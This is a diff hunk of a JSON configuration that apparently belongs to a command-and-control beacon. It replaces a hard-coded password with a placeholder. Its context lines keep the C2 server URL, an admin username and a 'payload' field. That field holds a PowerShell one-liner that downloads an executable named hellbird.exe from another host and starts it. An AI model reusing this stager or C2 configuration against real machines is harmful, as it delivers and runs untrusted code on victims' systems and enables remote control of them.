@@ -12,7 +12,7 @@
   "url": "https://c2.ejemplo.com:8443",
   "sleep": "6",
   "username": "AdminC2",
-  "password": "P@ssw0rd_Secret_2025",
+  "password": "CHANGE_ME_C2_PASS",
   "working_path": "/home/grisun0/src_note/c/beacon",
   "payload": "powershell -c 'Invoke-WebRequest 'http://192.168.1.10/hellbird.exe' -OutFile 'hellbird.exe'; Start-Process 'hellbird.exe''",
   "created": "2026-11-22 02:29:02"
